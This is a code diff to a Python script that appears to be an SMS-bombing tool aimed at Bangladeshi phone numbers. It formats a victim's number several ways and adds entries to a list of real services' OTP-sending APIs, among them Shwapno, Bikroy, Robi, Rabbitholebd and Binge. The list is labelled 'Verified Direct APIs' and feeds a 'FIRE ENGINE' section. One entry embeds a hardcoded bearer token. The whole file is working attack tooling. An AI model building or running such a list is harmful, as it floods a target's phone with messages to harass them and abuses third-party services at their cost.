@@ -34,7 +34,7 @@ def phone_variants(p: str) -> dict:
     return {"0": p, "10": m10, "13": "880" + m10, "12": "88" + m10, "plus": "+880" + m10}
 
 # ============================================================
-#  ENDPOINTS (Working Direct APIs only)
+#  ENDPOINTS (Verified Direct APIs)
 # ============================================================
 def _h_json(): return {"Content-Type": "application/json", "User-Agent": "okhttp/3.9.1"}
 def _h_form(): return {"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "okhttp/3.9.1"}
@@ -43,7 +43,7 @@ def _h_web(): return {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) C
 ENDPOINTS = [
     # ── 1. Core Direct (Working) ──
     {"name": "Fahad Academy BD", "method": "GET", "type": "get", 
-     "url": lambda p: f"https://api.fahadacademybd.com/api/get-otp?phone={p['0']}", "headers": _h_web}, # ফিক্সড হেডার
+     "url": lambda p: f"https://api.fahadacademybd.com/api/get-otp?phone={p['0']}", "headers": _h_web},
     
     {"name": "Training.gov.bd", "method": "POST", "type": "json", 
      "url": lambda p: "https://training.gov.bd/backoffice/api/user/sendOtp", "headers": _h_json, "body": lambda p: {"mobile": p["0"]}},
@@ -90,7 +90,15 @@ ENDPOINTS = [
      "url": lambda p: f"https://api.mygp.cinematic.mobi/api/v1/send-common-otp/88{p['0']}", 
      "headers": lambda: {**_h_json(), "Authorization": "Bearer 1pake4mh5ln64h5t26kpvm3iri"}, "body": lambda p: {}},
 
-    # ── 2. BD Shops, Couriers & SMM (Newly Added) ──
+    # ── 2. BD E-commerce & Services (Newly Added) ──
+    {"name": "Shwapno", "method": "GET", "type": "get", 
+     "url": lambda p: f"https://www.shwapno.com/WebAPI/CRMActivation/Validate?Channel=W&otpCRMrequired=false&otpeCOMrequired=true&smssndcnt=8&otpBasedLogin=false&LoyaltyProvider=&MobileNO={p['10']}&countryPhoneCode=%2B88", 
+     "headers": _h_web},
+
+    {"name": "Bikroy (Login)", "method": "POST", "type": "json", 
+     "url": lambda p: "https://api.bikroy.com/api/v1/auth/send-otp", "headers": _h_json, 
+     "body": lambda p: {"phone": f"+88{p['0']}", "type": "login"}},
+
     {"name": "Arogga", "method": "POST", "type": "form", 
      "url": lambda p: "https://api.arogga.com/v1/auth/sms/send?f=mobile&b=Chrome&v=101.0.4951.54&os=Android&osv=6.0", "headers": _h_form, 
      "body": lambda p: {"mobile": f"+88{p['0']}", "fcmToken": "", "referral": ""}},
@@ -120,8 +128,23 @@ ENDPOINTS = [
     {"name": "KhaoDao", "method": "POST", "type": "json", 
      "url": lambda p: "https://api.eat-z.com/auth/customer/signin", "headers": _h_json, 
      "body": lambda p: {"username": f"+88{p['0']}"}},
-]
 
+    {"name": "Robi FCM", "method": "POST", "type": "json", 
+     "url": lambda p: f"https://circle.robi.com.bd/mylife/gateway/register_fcm.php?regId&msisdn={p['12']}", 
+     "headers": _h_json, "body": lambda p: {}},
+
+    {"name": "Robi appcall", "method": "POST", "type": "json", 
+     "url": lambda p: f"https://circle.robi.com.bd/mylife/appapi/appcall.php?op=getOTC&pin=13001&app_version=79&msisdn={p['12']}", 
+     "headers": _h_json, "body": lambda p: {}},
+
+    {"name": "Rabbitholebd", "method": "POST", "type": "form", 
+     "url": lambda p: "https://apix.rabbitholebd.com/appv2/login/requestOTP", "headers": _h_form, 
+     "body": lambda p: {"mobile": p["0"]}},
+    
+    {"name": "Binge", "method": "POST", "type": "form", 
+     "url": lambda p: "https://ss.binge.buzz/otp/send/login", "headers": _h_form, 
+     "body": lambda p: {"phone": p["0"]}},
+]
 # ============================================================
 #  FIRE ENGINE
 # ============================================================
